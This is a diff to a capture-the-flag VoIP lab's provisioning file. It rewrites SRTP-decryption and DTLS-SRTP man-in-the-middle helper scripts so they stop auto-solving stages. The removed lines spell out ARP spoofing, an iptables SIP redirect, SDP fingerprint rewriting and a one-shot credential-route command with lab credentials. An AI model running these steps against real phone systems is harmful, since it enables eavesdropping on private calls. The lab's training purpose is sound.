@@ -99,49 +99,50 @@ write_files:
     permissions: '0755'
     content: |
       #!/usr/bin/env bash
-      # Flag stage 5a (EASY): "crack the SRTP" via SDES.
-      # Pulls the SDES master key from a=crypto in the captured SDP, then
-      # decrypts the SRTP media into a cleartext RTP pcap you can play back.
-      # For the HARD path (DTLS-SRTP keyed via secrets in CTI logs) use
-      # cti-crack.sh then srtp-dtls-decrypt.sh (stage 5b).
-      # usage: srtp-crack.sh <capture.pcap> [outdir]
+      # Flag stage 5a (SDES) PRIMITIVE: decrypt SDES-keyed SRTP once YOU have
+      # recovered the master key. It deliberately does NOT find the key for you --
+      # finding it is the stage. SDES carries the SRTP master key in the SDP
+      # a=crypto line over cleartext SIP; read your capture (sip-summary.sh is a
+      # good start) and work out which side's key the flag media uses before you
+      # pass it here. For the HARD path (DTLS-SRTP, no key in signaling) start at
+      # mitm/run-mitm.sh.
+      # usage: srtp-crack.sh <capture.pcap> --key <inline-base64> [outdir]
       set -euo pipefail
-      PCAP="${1:?usage: srtp-crack.sh <capture.pcap> [outdir]}"
-      OUTD="${2:-./srtp-out}"; mkdir -p "$OUTD"
-
-      echo "== a=crypto SDES key material in signaling =="
-      tshark -r "$PCAP" -Y 'sip && sdp' -V 2>/dev/null \
-        | grep -iE 'a=crypto|inline:' | sed 's/^ *//' | sort -u \
-        || echo "(none found — media may be DTLS-SRTP, not SDES)"
-      # The flag media is sent by the SDP *answerer* (the PBX): it encrypts with
-      # the key it announced in its 200 OK, and streams from its own IP. Pull
-      # both from the 200-OK-with-SDP so we decrypt the right direction.
-      B64=$(tshark -r "$PCAP" -Y 'sip.Status-Code==200 && sdp' -V 2>/dev/null \
-            | grep -oE 'inline:[A-Za-z0-9+/=]+' | head -n1 | cut -d: -f2 || true)
-      SRCIP=$(tshark -r "$PCAP" -Y 'sip.Status-Code==200 && sdp' -T fields -e ip.src 2>/dev/null \
-              | awk 'NF{print;exit}')
+      PCAP="${1:?usage: srtp-crack.sh <capture.pcap> --key <inline-base64> [outdir]}"; shift
+      B64=""; OUTD="./srtp-out"
+      while [ $# -gt 0 ]; do case "$1" in
+        --key) B64="${2:-}"; shift 2;;
+        *) OUTD="$1"; shift;;
+      esac; done
+      mkdir -p "$OUTD"
       if [ -z "$B64" ]; then
-        echo "No inline SDES key in a 200 OK answer; media may be DTLS-SRTP."
-        echo "Use the MITM path for stage 5b: /opt/ctf/mitm/run-mitm.sh"
-        exit 1
+        echo "No key supplied, so there is nothing to decrypt yet."
+        echo
+        echo "SDES hands you the SRTP master key in the clear: it is the base64"
+        echo "after 'inline:' on the a=crypto line in the SDP. But WHICH a=crypto?"
+        echo "The flag audio is sent by the party that ANSWERED the call (the PBX),"
+        echo "encrypted with the key IT announced in its 200 OK with SDP, from its"
+        echo "own IP. Recover that key from your own capture, then re-run:"
+        echo "    srtp-crack.sh <pcap> --key <inline-base64> [outdir]"
+        echo "(Feeding the caller's key, or the wrong stream, just yields noise.)"
+        exit 2
       fi
-      echo "recovered inline SDES key (base64): $B64  (media src: ${SRCIP:-unknown})"
-
-      echo; echo "== decrypting SRTP with srtp-decrypt =="
-      if ! command -v srtp-decrypt >/dev/null 2>&1; then
-        echo "srtp-decrypt not installed; run /opt/ctf/install-extra.sh"; exit 1
+      command -v srtp-decrypt >/dev/null 2>&1 || { echo "srtp-decrypt not installed; run /opt/ctf/install-extra.sh"; exit 1; }
+      # Isolate the one SRTP stream the key belongs to so it decrypts cleanly. The
+      # media source (the answering PBX leg) is the IP that sent the 200 OK + SDP;
+      # override with SRCIP=... if your capture differs.
+      if [ -z "${SRCIP:-}" ]; then
+        SRCIP=$(tshark -r "$PCAP" -Y 'sip.Status-Code==200 && sdp' -T fields -e ip.src 2>/dev/null | awk 'NF{print;exit}')
       fi
       # srtp-decrypt (gteissier) reads a *pcap* via libpcap (NOT a hex dump) and
-      # emits a text2pcap-style hexdump. Isolate the answerer's one SRTP stream
-      # so a single key decrypts cleanly, then rebuild cleartext RTP.
-      FILTER="rtp"; [ -n "$SRCIP" ] && FILTER="rtp && ip.src==$SRCIP"
+      # emits a text2pcap-style hexdump; its timestamps are MM:SS.usec.
+      FILTER="rtp"; [ -n "${SRCIP:-}" ] && FILTER="rtp && ip.src==$SRCIP"
       tshark -r "$PCAP" -Y "$FILTER" -w "$OUTD/srtp-stream.pcap" 2>/dev/null
       srtp-decrypt -k "$B64" < "$OUTD/srtp-stream.pcap" > "$OUTD/decrypted.txt" 2>"$OUTD/decrypt.log" || \
-        { echo "srtp-decrypt failed; see $OUTD/decrypt.log"; exit 1; }
-      # srtp-decrypt timestamps are MM:SS.usec, not epoch seconds.
+        { echo "srtp-decrypt failed -- wrong key, or the wrong stream direction? see $OUTD/decrypt.log"; exit 1; }
       text2pcap -t "%M:%S." -u 10000,10000 "$OUTD/decrypted.txt" "$OUTD/decrypted.pcap" 2>/dev/null
       echo "cleartext RTP -> $OUTD/decrypted.pcap"
-      echo "Now extract audio:  /opt/ctf/extract-media.sh $OUTD/decrypted.pcap $OUTD"
+      echo "The flag is SPOKEN in the audio, not printed. Extract the media and listen."
 
   # ----- offline media extraction (same logic as the dumper) ------------
   - path: /opt/ctf/extract-media.sh
@@ -537,9 +538,15 @@ write_files:
     permissions: '0755'
     content: |
       #!/usr/bin/env bash
-      # Stage 5b, credential route -- one-shot: terminate DTLS-SRTP as a cracked
-      # endpoint, export the SRTP key, decrypt the target's flag media and transcribe.
-      # Needs the DTLS endpoint's SIP creds (default 121/voip2024 -> ext 701).
+      # Stage 5b primitive -- credential route: become a valid DTLS-SRTP peer
+      # using a cracked endpoint's SIP creds, terminate the DTLS handshake, and
+      # EXPORT the leg's SRTP keying material. This is ONE link in the chain, not
+      # a full solve: it hands you a key and a raw media capture. Turning that
+      # into the spoken flag is still up to you (isolate the media stream, decrypt
+      # the SRTP with the exported key, rebuild cleartext RTP, extract the audio,
+      # and transcribe). Work out which direction's key you hold and why before
+      # you decrypt -- feeding srtp-decrypt the wrong key||salt produces garbage.
+      # Needs the DTLS endpoint's SIP creds (you must crack these first).
       # Env: TARGET, SIPUSER, SIPPASS, EXT, LIP, IFACE, MP.  Arg: [outdir]
       set -uo pipefail
       IFACE="${IFACE:-lab0}"; TGT="${TARGET:-10.13.37.10}"; ME="${LIP:-10.13.37.30}"
@@ -564,47 +571,69 @@ write_files:
       if [ "${#KM}" -ne 120 ]; then echo "!! SRTP keymat not exported (len=${#KM}). ssl.log:"; tail -8 ssl.log; exit 1; fi
       # target is the DTLS client (we offered setup:passive) -> it encrypts with the
       # CLIENT write key/salt: key=hex[0:32], salt=hex[64:92].
+      # The 120-hex blob is BOTH directions' key||salt. Only one direction
+      # carries the flag media -- think about who offered setup:passive and who
+      # therefore encrypts with the client vs server key before you slice it.
       CK="${KM:0:32}"; CS="${KM:64:28}"
       B64="$(python3 -c "import binascii,base64;print(base64.b64encode(binascii.unhexlify('$CK'+'$CS')).decode())")"
-      echo "[*] exported SRTP key (base64, client key||salt): $B64"
-      # isolate the target's SRTP media (drop the DTLS handshake records) and decrypt
-      tshark -r cap.pcap -Y "ip.src==$TGT && udp.dstport==$MP && !dtls" -w media.pcap 2>/dev/null
-      echo "[*] captured media packets: $(tshark -r media.pcap 2>/dev/null | wc -l)"
-      srtp-decrypt -k "$B64" < media.pcap > dec.txt 2>dec.log || { echo "srtp-decrypt failed:"; cat dec.log; exit 1; }
-      text2pcap -t "%M:%S." -u 10000,10000 dec.txt dec.pcap 2>/dev/null
-      echo "[*] cleartext RTP -> $OUTD/dec.pcap"
-      /opt/ctf/extract-media.sh dec.pcap "$OUTD" 2>&1 | tail -3
-      W="$(ls "$OUTD"/stream-*.wav 2>/dev/null | head -1)"
-      [ -n "$W" ] || { echo "no WAV produced"; exit 1; }
-      echo "[*] transcribing $W (verify the flag by ear):"
-      /opt/ctf/transcribe.sh "$W" 2>/dev/null || true
+      echo "[*] raw DTLS keying material (both directions, hex): $KM"
+      echo "[*] one candidate SRTP key (base64, client key||salt): $B64"
+      # Save the raw capture so you can isolate the media stream yourself. We do
+      # NOT auto-decrypt or transcribe here: that is the rest of the chain, and
+      # doing it by hand is the point of the hard flag.
+      sudo chmod a+r cap.pcap 2>/dev/null || true
+      echo "[*] raw capture saved -> $OUTD/cap.pcap"
+      echo "[*] next, on your own: isolate this leg's SRTP media (it is mixed with"
+      echo "    the DTLS handshake records), decrypt it with the correct key||salt,"
+      echo "    rebuild cleartext RTP, extract the audio, and transcribe it."
+      echo "    See docs/HINTS.md level 4 if you get stuck -- hints cost points."
   - path: /opt/ctf/mitm/run-mitm.sh
     permissions: '0755'
     content: |
       #!/usr/bin/env bash
-      # Guided orchestrator for the stage-5b active MITM. Walks the operator
-      # through the real attack; each step is a real tool, not a shortcut.
-      # Advanced students can run the steps by hand (see docs/FLAGS.md 5b).
+      # STAGE MAP for the stage-5b active DTLS-SRTP MITM -- this prints the shape
+      # of the attack, not a runnable solve. It launches nothing and fills in no
+      # arguments: each stage names the primitive and the question you must
+      # answer to use it. You run the primitives yourself, in order, deciding the
+      # interfaces, hosts and ports from the topology you observed in your capture.
+      # If this reads like a recipe you can paste, you have not understood it yet.
       set -euo pipefail
-      IFACE="${IFACE:-lab0}"; CALLER="${CALLER:-10.13.37.20}"; TARGET="${TARGET:-10.13.37.10}"
-      ME="${ME:-10.13.37.30}"
-      echo "== stage 5b: active DTLS-SRTP MITM =="
-      echo "1) our DTLS cert fingerprint:"
-      FP="$(/opt/ctf/mitm/dtls-keyexport.sh fingerprint)"; echo "   $FP"
-      echo "2) go on-path (new terminal): sudo /opt/ctf/mitm/arpspoof.py $CALLER $TARGET $IFACE"
-      echo "   and enable forwarding:     sudo sysctl -w net.ipv4.ip_forward=1"
-      echo "3) redirect SIP to the proxy: sudo iptables -t nat -A PREROUTING -p udp --dport 5060 -j REDIRECT --to 5070"
-      echo "4) run the SDP rewriter:      sudo /opt/ctf/mitm/sip-mitm.py --target $TARGET --listen 0.0.0.0:5070 --mediahost $ME --fingerprint $FP"
-      echo "5) bridge DTLS + export keys: dtls-keyexport.sh serve/connect on the media ports (prints SRTP key|salt)"
-      echo "6) decrypt with the leg key:  /opt/ctf/srtp-dtls-decrypt.sh <mitm-capture.pcap> --srtp-key <exported-b64>"
-      echo "Then extract-media.sh for the flag audio. See docs/FLAGS.md and docs/HINTS.md."
-      echo
-      echo "== shortcut: credential route (no ARP spoof needed) =="
-      echo "If you cracked a DTLS endpoint's SIP creds (svcrack / cti-crack), you"
-      echo "ARE a valid DTLS peer: place the call yourself and terminate DTLS. One shot:"
-      echo "   SIPUSER=121 SIPPASS=voip2024 EXT=701 /opt/ctf/mitm/dtls-cred-extract.sh"
-      echo "It offers our fingerprint + setup:passive, exports the SRTP key via"
-      echo "openssl, then decrypts + transcribes the flag automatically."
+      cat <<'MAP'
+      == stage 5b: active DTLS-SRTP MITM -- why it works ==
+      DTLS-SRTP's media key is negotiated inside the handshake with ECDHE, so it
+      has forward secrecy: you cannot recover it from a passive capture and you
+      cannot brute-force it. What you CAN attack is trust. Each side decides which
+      peer certificate to trust from the a=fingerprint in the SDP -- and that SDP
+      rode over cleartext, unauthenticated SIP. Whoever controls what each party
+      sees in that SDP controls which certificate each party trusts.
+
+      Stages (each is a real primitive under /opt/ctf/mitm/ -- figure out its args):
+        1. Learn your own DTLS identity.      tool: dtls-keyexport.sh fingerprint
+           Q: what value must the victims be tricked into trusting instead of
+              the PBX's real fingerprint?
+        2. Get on the path between caller and target on the hub.   tool: arpspoof.py
+           Q: which two hosts must believe you are each other, and what kernel
+              setting must be on so you forward rather than drop their traffic?
+        3. Make SIP flow through your proxy.                       tool: iptables
+           Q: which transport/port carries SIP, and where are you redirecting it?
+        4. Rewrite the SDP so both legs trust YOUR cert.           tool: sip-mitm.py
+           Q: which SDP attribute do you overwrite, and with the value from (1)?
+        5. Terminate DTLS on each leg and export that leg's keys.  tool: dtls-keyexport.sh
+           Q: you now hold a key per direction -- which direction carries the
+              flag media, and is it the client or the server write key||salt?
+        6. Decrypt, rebuild RTP, extract audio, transcribe.        your chain
+           Q: feeding the wrong key||salt yields garbage -- how do you know
+              yours is right before you trust the transcript?
+
+      Alternative technique -- credential pivot (no ARP spoof):
+      If you have cracked a DTLS endpoint's SIP password, you can register AS that
+      endpoint and place the call yourself, terminating DTLS as a legitimate peer.
+      The primitive dtls-cred-extract.sh performs that call and exports the leg's
+      key material -- it stops there. Decrypt/extract/transcribe is still yours.
+
+      Hints (docs/HINTS.md level 4) cost points. Full spoilers live only in the
+      instructor answer key, not here.
+      MAP
 
   # ===== LOCAL MODELS (offline analysis; grounded + verifiable) =========
   - path: /opt/ctf/install-models.sh
